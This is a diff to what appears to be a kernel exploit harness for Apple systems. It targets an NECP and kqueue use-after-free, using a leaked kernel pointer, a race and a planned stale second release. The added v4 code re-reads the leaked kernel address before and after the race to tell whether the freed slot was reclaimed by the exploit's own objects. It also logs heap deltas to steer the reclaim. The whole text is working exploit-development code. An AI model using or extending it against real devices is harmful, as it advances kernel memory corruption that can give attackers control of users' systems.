@@ -58,7 +58,7 @@
 
 /* v3 (2026-12-13): the address map BEFORE the second put, the SELF reclaim
    mode, and the honest flow verdict. */
-#define T8_BUILD @"t8-necp-reclaim-v3-observe"   /* v2: the READBACK (the 02:25
+#define T8_BUILD @"t8-necp-reclaim-v4-witness"   /* v4: the witness map (the
    receipt: the armed race HIT + 512/512 flows + SURVIVED — but the
    silent-corruption receipt was discarded with the fd close). */
 
@@ -310,6 +310,19 @@ static void *t8_closer(void *arg) {
     uint64_t e1 = [P063AioKqueueLeak witnessEntryKptr];
     t8_log("STEP1 anchor E1=0x%llx (the 84530 oracle — the zone neighborhood)",
            (unsigned long long)e1);
+    /* v4 WITNESS MAP — the P063 v5 law read four deep: SAME value across
+       observations = deterministic self-recycle; MOVED = the neighborhood
+       went to churn. Logged pre-race so the post-race re-run (STEP5c) has
+       the reference. */
+    uint64_t wpre[3] = {0, 0, 0};
+    for (int wi = 0; wi < 3; wi++) {
+        wpre[wi] = [P063AioKqueueLeak witnessEntryKptr];
+        t8_log("STEP1 witness[%d] entry=0x%llx %s", wi,
+               (unsigned long long)wpre[wi],
+               wpre[wi] == 0 ? "(zero)" :
+               wpre[wi] == e1 ? "(= E1 — the slot self-recycles)" :
+               "(moved — the zone is churning)");
+    }
 
     /* STEP 2 — the NECP stage */
     t8_nfd = necp179_open_fd();
@@ -530,21 +543,43 @@ static void *t8_closer(void *arg) {
                "victim address is unknown this run");
     t8_log("STEP5b self mode=%s self entries pending=%d",
            t8_self_mode ? "ON" : "off", t8_self_n);
+    /* v4: when the racer's knote is invisible (nv=0) the deltas still mean
+       something against the SAME-BOOT anchor E1. */
+    uint64_t anchor5b = victim ? victim : e1;
     int self_at_victim = -1, self_candidates = 0;
     if (t8_self_mode && t8_self_kq >= 0) {
         uint64_t se[T8_SELF_N];
         int ns = t8_kq_entries(t8_self_kq, se, T8_SELF_N);
         for (int i = 0; i < ns; i++) {
-            uint64_t delta = victim ? (se[i] - victim) : 0;
+            uint64_t delta = se[i] - anchor5b;
             if (victim && se[i] == victim) { self_at_victim = i; self_candidates++; }
             else if (victim && se[i] > victim && delta % 0xc0 == 0 && delta / 0xc0 <= 64)
                 self_candidates++;
-            t8_log("STEP5b self[%d] entry=0x%llx  delta from victim=0x%llx", i,
-                   (unsigned long long)se[i], (unsigned long long)delta);
+            t8_log("STEP5b self[%d] entry=0x%llx  delta from %s=0x%llx", i,
+                   (unsigned long long)se[i], victim ? "victim" : "E1",
+                   (unsigned long long)delta);
         }
         t8_log("STEP5b self map: %d of %d pending entries visible, %d in the "
-               "victim's 0xc0 ladder, at the freed slot itself: %s",
-               ns, t8_self_n, self_candidates, self_at_victim >= 0 ? "YES" : "no");
+               "%s 0xc0 ladder, at the freed slot itself: %s",
+               ns, t8_self_n, self_candidates, victim ? "victim's" : "E1's",
+               self_at_victim >= 0 ? "YES" : "no");
+    }
+    /* v4 STEP5c — the post-race witness re-run. The P063 v5 law decides the
+       reclaim question WITHOUT the panic: SAME as pre-race = the slot
+       self-recycled into our own aio family (the second put then hits our
+       own object — the panic-at-exit path); MOVED = a foreign claimant took
+       the neighborhood (the battery's necp_client_flow 0xb0 class). */
+    uint64_t wpost1 = [P063AioKqueueLeak witnessEntryKptr];
+    uint64_t wpost2 = [P063AioKqueueLeak witnessEntryKptr];
+    {
+        const char *wverdict =
+            (wpost1 == 0 || wpost2 == 0) ? "WITNESS DEAD post-race" :
+            (wpost1 == wpost2 && wpost1 == e1) ? "SAME — the slot self-recycled into the aio family" :
+            (wpost1 == wpost2) ? "MOVED-CONSISTENT — a non-aio claimant holds the old neighborhood" :
+            "MOVED-UNSTABLE — the zone churned post-race";
+        t8_log("STEP5c post-race witness: 0x%llx / 0x%llx (pre-race E1=0x%llx): %s",
+               (unsigned long long)wpost1, (unsigned long long)wpost2,
+               (unsigned long long)e1, wverdict);
     }
 
     /* STEP 6 — the second put (the stale release). What it does is fixed by
